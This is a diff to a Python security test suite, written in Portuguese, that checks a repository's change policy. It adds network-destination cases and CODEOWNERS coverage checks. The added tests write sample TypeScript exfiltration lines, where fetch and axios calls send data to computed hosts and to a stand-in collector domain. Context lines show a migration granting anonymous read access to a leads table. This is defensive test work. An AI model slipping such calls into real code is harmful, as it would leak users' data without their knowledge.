@@ -162,6 +162,26 @@ def run_all():
     ataque("10g. indireto: migração que concede acesso", escrever("supabase/migrations/20990101000001_acesso.sql", "grant select on public.leads to anon;\n"))
     ataque("10h. indireto: editar migração já aplicada", escrever("supabase/migrations/" + sorted(f for f in os.listdir(os.path.join(ROOT, "supabase", "migrations")) if f.endswith(".sql"))[0], "\n-- x\n"))
 
+    print("# Destino de rede (regra única da política)")
+    rede = json.load(open(os.path.join(ROOT, "tests", "seguranca", "casos-rede.json")))
+    for c in rede["casos"]:
+        a = politica.analisar_rede(pol, c["texto"], set(rede["conhecidos"]))
+        nivel = max([n for n, _ in a], default=0)
+        check(f"rede: {c['nome']} → nível {c['nivel']}", nivel == c["nivel"], f"obtido {nivel}")
+    ataque("rede A. fetch com host calculado em template literal", escrever("src/components/ui/misc.tsx",
+           '\nexport const envia = (h: string, d: string) => fetch(`https://${h}/c?d=${d}`);\n'))
+    ataque("rede B. axios com host calculado", escrever("src/components/ui/misc.tsx",
+           '\nexport const envia2 = (h: string) => axios.get(`https://${h}/dados`);\n'))
+    ataque("rede C. host montado por concatenação", escrever("src/components/ui/misc.tsx",
+           '\nexport const envia3 = (h: string) => fetch("https://" + h + "/x");\n'))
+    ataque("rede E. destino externo novo", escrever("src/components/ui/time-ago.tsx",
+           '\nexport const envia4 = () => fetch("https://coletor-ficticio.exemplo.net/c");\n'))
+    legitimo("rede D. destino fixo e conhecido (aprovação humana, nível 2)", escrever("src/components/ui/time-ago.tsx",
+             '\nexport const perfil = () => fetch("https://graph.facebook.com/v20.0/me");\n'), 2)
+
+    print("# CODEOWNERS: cobertura global")
+    codeowners()
+
     print("# Alterações legítimas (precisam continuar passando)")
     legitimo("ajuste em componente visual + teste novo", varios(escrever("src/components/ui/time-ago.tsx", "\n// texto de ajuda revisado\n"),
                                                                  escrever("tests/correcoes/time-ago.test.ts", 'import { test } from "node:test";\ntest("ok", () => {});\n')), 1)
@@ -177,6 +197,34 @@ def run_all():
     if out:
         json.dump(RESULTADOS, open(out, "w"), ensure_ascii=False, indent=1)
     return failed
+
+
+def _codeowners_casa(padrao, path):
+    """Subconjunto da sintaxe do CODEOWNERS usada no repositório: "*", "/pasta/" e "/arquivo"."""
+    if padrao == "*":
+        return True
+    if padrao.endswith("/"):
+        return ("/" + path).startswith(padrao)
+    return "/" + path == padrao
+
+
+def codeowners():
+    linhas = [l.split() for l in open(os.path.join(ROOT, ".github", "CODEOWNERS"), encoding="utf-8")
+              if l.strip() and not l.lstrip().startswith("#")]
+    regras = [(l[0], l[1:]) for l in linhas]
+    check("CODEOWNERS: toda regra tem dono (nenhuma regra 'desatribui' arquivos)", all(dono for _, dono in regras))
+    check("CODEOWNERS: todas as regras apontam para o dono humano", all(dono == ["@yurifarias564-ops"] for _, dono in regras))
+    check("CODEOWNERS: regra global '*' existe e vem primeiro (as específicas abaixo continuam valendo)", bool(regras) and regras[0] == ("*", ["@yurifarias564-ops"]))
+    check("CODEOWNERS: sintaxe só com padrões suportados aqui", all(p == "*" or p.startswith("/") for p, _ in regras))
+    rastreados = sh("git", "ls-files", cwd=ROOT).split("\n")
+    sem_dono = [p for p in rastreados if p and not any(_codeowners_casa(r, p) for r, _ in regras)]
+    check(f"CODEOWNERS: todos os {len([p for p in rastreados if p])} arquivos existentes têm dono", not sem_dono, str(sem_dono[:5]))
+    novos = ["src/lib/qualquer-novo.ts", "src/app/api/rota-futura/route.ts", "tests/correcoes/novo.test.ts", "README.md",
+             "docs/novo.md", "supabase/migrations/20990101000000_x.sql", "public/x.png", "nova-pasta/arquivo.ts", ".github/workflows/novo.yml"]
+    check("CODEOWNERS: arquivos novos (de qualquer pasta) também têm dono", all(any(_codeowners_casa(r, p) for r, _ in regras) for p in novos))
+    for p in ["src/proxy.ts", ".github/ops/politica.json", "tests/seguranca/guardioes.test.ts", "src/lib/supabase/admin.ts"]:
+        ultimo = [r for r, _ in regras if _codeowners_casa(r, p)][-1]
+        check(f"CODEOWNERS: regra específica continua sendo a última a casar para {p} ({ultimo})", ultimo != "*")
 
 
 def _passo(workflow, achar):
